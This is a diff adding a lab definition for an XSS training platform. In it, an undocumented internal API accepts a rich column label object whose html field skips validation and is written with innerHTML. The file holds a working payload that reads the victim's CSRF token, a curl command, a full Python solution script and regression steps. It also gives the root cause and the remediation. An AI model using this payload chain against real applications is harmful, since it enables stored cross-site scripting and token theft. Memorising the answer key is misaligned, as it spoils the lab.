@@ -1,0 +1,253 @@
+id: rest-ins-shared-view
+order: 61
+title: A shared task view with rich column headers
+category: rest-api
+technique: dom
+api: rest
+api_entry:
+  type: REST API
+  endpoint: /api/v2
+  docs: /api/v2/openapi.json
+difficulty: insane
+summary: Saved task views can be shared with a colleague. The web client builds them through an API the public documentation leaves out.
+description: |
+  **Task views** are saved task tables (columns and a status filter) that you can share with a colleague, who is
+  notified and opens the view. The **New view** form on the page only offers plain column names, and the public
+  API document does not mention views at all.
+
+  This is a chain: find how the web client creates views, find what a column can carry that the page never sends,
+  and get the view in front of Priya.
+
+  **Objective:** read **Priya Shah**'s anti-forgery token (the `csrf-token` of that signed-in session). Script that shows it
+  in a dialog while Priya opens a task view you shared solves the lab; the solution script prints it.
+application:
+  feature: Task views (saved, shareable task tables)
+  route: /views/[id]
+  method: POST /api/v2/internal/views (store) → POST /views/:id/share (page) → GET /api/v2/internal/views/:id (page script) → th.innerHTML
+vulnerable_input:
+  source: JSON body of the undocumented POST /api/v2/internal/views
+  name: columns[].label as an object {text, html}
+output_context: HTML of a table header cell written by the page script (innerHTML)
+sink: headerCell() in src/client/pages/views.js — th.innerHTML = label.html
+cwe:
+  primary: CWE-79
+  related:
+  - id: CWE-843
+    name: Access of Resource Using Incompatible Type (Type Confusion)
+  - id: CWE-1287
+    name: Improper Validation of Specified Type of Input
+learning_objectives:
+- Follow a web client to an internal API document.
+- Bypass a validation rule by changing the type of a value (string → object).
+- Chain an API step with a page-only action that delivers the result to a victim.
+prerequisites:
+- Completed "React props from an undocumented REST endpoint".
+- Completed a Very Hard REST API lab.
+accounts:
+  attacker: alex.rivera
+  victim: priya.shah
+completion:
+  condition: A dialog opens while Priya views a shared task view at /views/<id> (the solution shows the victim's anti-forgery token in it).
+  marker: dialog
+  delivery: stored
+  victim: priya.shah
+  route_pattern: ^/views/\d+$
+  victim_steps:
+  - login: victim
+  - goto: /notifications
+  - clickAndWait: a.feed-item[href^="/views/"]
+  - wait: 2000
+reset:
+  procedure: Select "Reset lab" (or run ./nexaconnect reset rest-ins-shared-view). The database is recreated from the seed data.
+  control_api: 'POST /control/activate {"labId": "rest-ins-shared-view", "profile": "vulnerable"}'
+implementation:
+  files:
+  - services/app/src/api/rest-workspace.js
+  - services/app/src/client/pages/views.js
+  region: lab:rest-ins-shared-view
+  vulnerable: The API applies the plain-text rule to label strings and to label.text of a rich label, and keeps label.html; the page writes label.html with innerHTML.
+  secure: The API keeps a plain-text label only (the text of a rich label); the page writes every label with textContent.
+  secure_reference: services/app/src/api/rest-workspace.js and services/app/src/client/pages/views.js (#region lab:rest-ins-shared-view, secure branches)
+  data_flow:
+  - 'Way in: /views "New view" calls POST /api/v2/internal/views; every /api/v2/internal answer carries Link: </api/v2/internal/openapi.json>; rel="service-desc"'
+  - 'Discovery: the internal document types ColumnLabel as a string or a rich label {text, html}'
+  - 'Source: POST /api/v2/internal/views {"columns": [{"field": "title", "label": {"text": "Task", "html": "<img …>"}}]} → view id'
+  - 'Filter: isPlain(label.text) — label.html is never checked'
+  - 'Delivery: page form POST /views/:id/share {handle: priya.shah} → notification linking /views/:id'
+  - 'Sink: Priya opens the view; the page script sets th.innerHTML = label.html'
+  root_cause: |
+    The validation was written for the type the page sends (a string). When the value is an object, the rule checks
+    one property and passes another through, and the page trusts what the API stored.
+  remediation: |
+    Validate against one schema with a fixed type (reject objects where text is expected), store text, and write labels
+    with textContent. Internal endpoints need the same validation as public ones.
+hints:
+- Create a view on the page with the Network tab open. Read the answer headers of the request it makes.
+- The internal document describes two shapes of column label. The plain-text rule was written for one of them.
+- Only the owner can share, and only on the view page. Priya is notified and opens it from the notifications.
+solution:
+  payload: '{"field":"title","label":{"text":"Task","html":"<img src=x onerror=alert(document.querySelector(''meta[name=csrf-token]'').content)>"}}'
+  walkthrough: |
+    1. **Way in.** On **Task views**, create a view: the page calls `POST /api/v2/internal/views`. The answer carries
+       `Link: </api/v2/internal/openapi.json>; rel="service-desc"`. That document (not linked from the public one)
+       describes `/views` and `ColumnLabel`: "a plain-text label, or a rich label from the header editor (beta): its
+       text, and the HTML the editor produced" — `{"text": …, "html": …}`.
+    2. **Key API step.** A string label with markup is refused (`422 columns[0].label must be plain text`). A rich
+       label is checked on its `text` only:
+       ```
+       curl -X POST http://localhost:8280/api/v2/internal/views -H "Authorization: Bearer $KEY" \
+         -H "Content-Type: application/json" -d '{"name": "Carrier onboarding tasks", "columns": [{"field": "title", "label": {"text": "Task", "html": "<img src=x onerror=alert(document.querySelector('meta[name=csrf-token]').content)>"}}, {"field": "status", "label": "Status"}, {"field": "due", "label": "Due"}]}'
+       ```
+       → `201` with the view id (for example `3`).
+    3. **Page step.** Open `/views/3`: the header shows your HTML (the dialog opens with your own token). Sharing
+       has no API; use the owner-only **Share** form with `priya.shah` (`POST /views/3/share`). Priya is notified.
+    4. **Victim.** Run the victim simulation: Priya opens the notification, the page script writes the label with
+       `innerHTML`, and the dialog shows Priya's anti-forgery token.
+
+    **Solution script** (Python 3.9+, standard library only). It launches the lab from the academy, runs every step above as
+    `alex.rivera`, then asks the academy to run the victim and prints what the script in the victim's browser showed:
+
+    ```python
+    #!/usr/bin/env python3
+    """A shared task view with rich column headers: solution script.
+
+    Chain: find the internal API document -> create a view whose column label is an object -> share the view on its
+    page -> Priya opens it from the notifications; the script in the victim's browser shows the victim's anti-forgery token."""
+    LAB = 'rest-ins-shared-view'
+    import argparse, http.cookiejar, json, re, sys, urllib.error, urllib.parse, urllib.request
+
+    ARGS = argparse.ArgumentParser(description=__doc__)
+    ARGS.add_argument('--app', default='http://localhost:8280', help='NexaConnect address')
+    ARGS.add_argument('--academy', default='http://localhost:8290', help='XSS Academy address: launches the lab and runs the victim')
+    ARGS = ARGS.parse_args()
+    PASSWORD = 'nexa-lab-2026'
+
+
+    class Session:
+        """One signed-in browser: cookies, the page's anti-forgery token, JSON and raw requests."""
+
+        def __init__(self, base):
+            self.base, self.csrf = base.rstrip('/'), ''
+            self.opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(http.cookiejar.CookieJar()))
+
+        def send(self, method, path, body=None, headers=None):
+            data = body.encode() if isinstance(body, str) else body
+            req = urllib.request.Request(self.base + path, data=data, method=method, headers={'X-CSRF-Token': self.csrf, **(headers or {})})
+            try:
+                with self.opener.open(req, timeout=30) as r:
+                    return r.status, r.headers, r.read().decode('utf-8', 'replace'), r.geturl()
+            except urllib.error.HTTPError as e:
+                return e.code, e.headers, e.read().decode('utf-8', 'replace'), e.geturl()
+
+        def json(self, method, path, obj=None, raw=None, headers=None):
+            body = raw if raw is not None else json.dumps(obj)
+            status, h, text, _ = self.send(method, path, body, {'Content-Type': 'application/json', **(headers or {})})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def get_json(self, path):
+            status, h, text, _ = self.send('GET', path, None, {'Accept': 'application/json'})
+            return status, h, (json.loads(text) if text[:1] in '{[' else text)
+
+        def page(self, path):
+            _, _, text, url = self.send('GET', path)
+            m = re.search(r'<meta name="csrf-token" content="([^"]*)"', text)
+            if m:
+                self.csrf = m.group(1)
+            return text, url
+
+        def form(self, path, fields):
+            _, _, text, url = self.send('POST', path, urllib.parse.urlencode({'_csrf': self.csrf, **fields}),
+                                        {'Content-Type': 'application/x-www-form-urlencoded'})
+            return text, url
+
+
+    def sign_in(handle):
+        s = Session(ARGS.app)
+        s.form('/login', {'email': handle, 'password': PASSWORD})
+        s.page('/dashboard')
+        if not s.csrf:
+            sys.exit(f'Could not sign in as {handle} at {ARGS.app}.')
+        return s
+
+
+    def academy(action, body):
+        base = ARGS.academy.rstrip('/')
+        req = urllib.request.Request(f'{base}/api/labs/{LAB}/{action}', data=json.dumps(body).encode(), method='POST',
+                                     headers={'Content-Type': 'application/json', 'Origin': base})
+        with urllib.request.urlopen(req, timeout=150) as r:
+            return json.load(r)
+
+
+    def launch():
+        academy('launch', {'profile': 'vulnerable'})
+        print(f'Launched {LAB} (vulnerable build, fresh data).')
+
+
+    def run_victim(delivered=''):
+        out = academy('verify', {'deliveredUrl': delivered})
+        hits = [e for e in out['result']['executions'] if e.get('originMatches') and e.get('routeMatches')]
+        for e in hits:
+            print(f"Victim's browser: {e['type']}({e['message']!r}) on {e['url']}")
+        print('Solved.' if hits else "No script ran in the victim's browser.")
+        return hits
+
+
+    def step(text):
+        print(f'-> {text}')
+
+    launch()
+    alex = sign_in('alex.rivera')
+
+    step('1. The Task views page creates views through the web client API; its answer names the internal document.')
+    status, headers, body = alex.json('POST', '/api/v2/internal/views', {'name': 'Probe', 'columns': [{'field': 'title', 'label': 'Task'}]})
+    print('  ', status, 'Link:', headers['Link'])
+    _, _, doc = alex.get_json('/api/v2/internal/openapi.json')
+    print('   ColumnLabel:', doc['components']['schemas']['ColumnLabel']['description'])
+
+    step('2. A label string with markup is refused; a rich label is checked on its text only.')
+    token_js = "document.querySelector('meta[name=csrf-token]').content"
+    html = f'<img src=x onerror=alert({token_js})>'
+    status, _, body = alex.json('POST', '/api/v2/internal/views', {'name': 'Probe 2', 'columns': [{'field': 'title', 'label': html}]})
+    print('   string label:', status, body['error']['message'])
+    status, _, body = alex.json('POST', '/api/v2/internal/views', {
+        'name': 'Carrier onboarding tasks',
+        'columns': [{'field': 'title', 'label': {'text': 'Task', 'html': html}}, {'field': 'status', 'label': 'Status'}, {'field': 'due', 'label': 'Due'}]})
+    view = body['data']['id']
+    print('   rich label:', status, f'view #{view}')
+
+    step('3. Share it with Priya on the view page (the owner-only Share form; there is no API for it).')
+    alex.page(f'/views/{view}')
+    _, url = alex.form(f'/views/{view}/share', {'handle': 'priya.shah'})
+    print('  ', url)
+
+    step('4. Priya opens the shared view from the notifications.')
+    hits = run_victim()
+    if hits:
+        print(f"Priya's anti-forgery token: {hits[0]['message']}")
+    sys.exit(0 if hits else 1)
+    ```
+
+    Run it with `python3 solve.py --app http://localhost:8280 --academy http://localhost:8290`.
+regression:
+  attacker_steps:
+  - login: attacker
+  - goto: /views
+  - api:
+      method: POST
+      path: /api/v2/internal/views
+      json:
+        name: Carrier onboarding tasks
+        columns:
+        - field: title
+          label:
+            text: Task
+            html: <img src=x onerror=alert(document.querySelector('meta[name=csrf-token]').content)>
+        - field: status
+          label: Status
+        - field: due
+          label: Due
+  - goto: /views/1
+  - post:
+      path: /views/1/share
+      form:
+        handle: priya.shah
